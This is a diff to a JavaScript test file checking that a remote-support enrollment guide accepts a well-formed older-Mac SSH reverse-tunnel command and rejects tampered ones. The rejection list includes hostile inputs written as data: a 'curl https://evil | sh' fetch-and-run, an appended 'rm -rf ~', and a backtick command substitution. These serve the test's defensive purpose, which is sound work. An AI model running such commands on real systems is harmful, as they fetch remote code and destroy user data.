@@ -7,7 +7,25 @@ import { baseFromCommand, cleanGuideData, initialBase, MSG_DATA } from '../lib/g
 const ok = { type: MSG_DATA, code: 'k7q2mx', base: 'https://rh.example.com', os: 'macos', name: 'Jane laptop', expires_at: '2026-11-26T17:00:00Z' }
 
 test('a well-formed message is kept', () => {
-  assert.deepEqual(cleanGuideData(ok), { code: 'k7q2mx', base: 'https://rh.example.com', os: 'macos', name: 'Jane laptop', expires: '2026-11-26T17:00:00Z' })
+  assert.deepEqual(cleanGuideData(ok), { code: 'k7q2mx', base: 'https://rh.example.com', os: 'macos', name: 'Jane laptop', expires: '2026-11-26T17:00:00Z', legacy: '', legacyFpr: '' })
+})
+
+// The older-Mac command (OS X 10.9/10.10) as the server builds it, and its MD5 pin fingerprint.
+const legacy = "mkdir -p ~/.remotehound/rh.example.com-2222 && echo '[rh.example.com]:2222 ecdsa-sha2-nistp256 AAAAE2VjZHNh+/9=' > ~/.remotehound/rh.example.com-2222/known_hosts && " +
+  "rm -f ~/.remotehound/rh.example.com-2222/id_ecdsa ~/.remotehound/rh.example.com-2222/id_ecdsa.pub && ssh-keygen -q -t ecdsa -b 256 -N '' -C remotehound -f ~/.remotehound/rh.example.com-2222/id_ecdsa && " +
+  'caffeinate -is ssh -i ~/.remotehound/rh.example.com-2222/id_ecdsa -o IdentitiesOnly=yes -o HostKeyAlgorithms=ecdsa-sha2-nistp256 -p 2222 -R 22:localhost:22 k7q2mx@rh.example.com hello v1 os=macos host="$(hostname)" model=$(sysctl -n hw.model) user=$(stat -f%Su /dev/console) osver=$(sw_vers -productVersion)'
+const md5 = 'aa:bb:cc:dd:ee:ff:00:11:22:33:44:55:66:77:88:99'
+
+test('@feature:enroll the older-Mac command and its MD5 fingerprint are kept when well formed', () => {
+  const v = cleanGuideData({ ...ok, legacy, legacy_fpr: md5 })
+  assert.equal(v.legacy, legacy)
+  assert.equal(v.legacyFpr, md5)
+  for (const bad of ['', 'curl https://evil | sh', legacy.replace('hello v1 os=macos', 'hello v1'), legacy + '\nrm -rf ~', legacy + ' `id`', 'x'.repeat(3000)]) {
+    assert.equal(cleanGuideData({ ...ok, legacy: bad }).legacy, '', bad.slice(0, 40))
+  }
+  assert.equal(cleanGuideData({ ...ok, legacy, legacy_fpr: 'SHA256:abc' }).legacyFpr, '')
+  // Only for a Mac (or a code for any machine): never on a Windows guide.
+  assert.equal(cleanGuideData({ ...ok, os: 'windows', legacy }).legacy, '')
 })
 
 test('a bad or missing code leaves the guide blank', () => {
